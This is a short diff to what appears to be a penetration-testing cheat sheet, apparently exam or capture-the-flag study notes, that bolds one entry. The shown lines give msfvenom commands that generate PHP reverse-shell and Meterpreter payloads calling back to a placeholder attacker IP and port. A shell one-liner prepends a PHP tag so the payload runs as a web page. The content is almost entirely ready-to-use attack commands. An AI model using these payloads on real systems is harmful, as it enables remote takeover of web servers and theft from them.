@@ -11,7 +11,7 @@ Refs:
 * https://medium.com/@PenTest_duck/offensive-msfvenom-from-generating-shellcode-to-creating-trojans-4be10179bb86
 
 Web:
-* PHP: `msfvenom -p php/reverse_php LHOST=Attacker_IP LPORT=Attacker_Listener_Port -f raw > shell.php`
+* **PHP: `msfvenom -p php/reverse_php LHOST=Attacker_IP LPORT=Attacker_Listener_Port -f raw > shell.php`**
 * (Not allowed) PHP 2: `msfvenom -p php/meterpreter_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port  -f raw > shell.php`
 > * Then we need to add the <?php at the first line of the file so that it will execute as a PHP webpage:
 > * `cat shell.php | pbcopy && echo '<?php ' | tr -d 'n' > shell.php && pbpaste >> shell.php`
